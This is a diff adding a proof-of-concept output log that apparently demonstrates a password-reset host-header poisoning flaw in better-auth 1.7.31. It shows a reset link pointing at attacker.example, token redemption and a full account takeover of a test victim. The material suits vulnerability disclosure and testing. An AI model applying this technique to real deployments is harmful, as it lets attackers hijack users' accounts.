@@ -1,0 +1,19 @@
+better-auth=1.7.31 listening=http://172.31.2.11:33222
+=== 1. sign up victim ===
+{"token":"EafDMnFlcWMun2tfCRx2OBSAVW7cDHI3","user":{"name":"Victim","email":"victim@example.com","emailVerified":false,"createdAt":"2026-12-18T20:56:11.569Z","updatedAt":"2026-12-18T20:56:11.569Z","id":"kEuCN7Ca3oipeNMxlkfjNtifNJ4PkIRI"}}
+[HTTP 200]
+=== 2. attacker triggers password reset with poisoned Host/Origin ===
+{"status":true,"message":"If this email exists in our system, check your email for the reset link"}
+[HTTP 200]
+=== 3. server-generated email link points at attacker host ===
+RESET_URL=http://attacker.example/api/auth/reset-password/ZycJdQqB812cUBoGA3unUX8n?callbackURL=http%3A%2F%2Fattacker.example%2Fdone
+RESET_TOKEN=ZycJdQqB812cUBoGA3unUX8n
+=== 4. attacker redeems token on victim origin ===
+{"status":true}
+[HTTP 200]
+=== 5. attacker signs in as victim ===
+{"redirect":false,"token":"jMyCqnRv04NZb7zynPrr8QFYpZhSithC","user":{"name":"Victim","email":"victim@example.com","emailVerified":false,"createdAt":"2026-12-18T20:56:11.569Z","updatedAt":"2026-12-18T20:56:11.569Z","id":"kEuCN7Ca3oipeNMxlkfjNtifNJ4PkIRI"}}
+[HTTP 200]
+=== 6. taken-over session ===
+{"session":{"id":"pfgEWKQnLmJU9s88af3RofKRKciKctx8","createdAt":"2026-12-18T20:56:12.160Z","updatedAt":"2026-12-18T20:56:12.160Z","userId":"kEuCN7Ca3oipeNMxlkfjNtifNJ4PkIRI","expiresAt":"2026-12-25T20:56:12.159Z","token":"jMyCqnRv04NZb7zynPrr8QFYpZhSithC","ipAddress":"","userAgent":""},"user":{"id":"kEuCN7Ca3oipeNMxlkfjNtifNJ4PkIRI","createdAt":"2026-12-18T20:56:11.569Z","updatedAt":"2026-12-18T20:56:11.569Z","email":"victim@example.com","emailVerified":false,"name":"Victim"}}
+[HTTP 200]
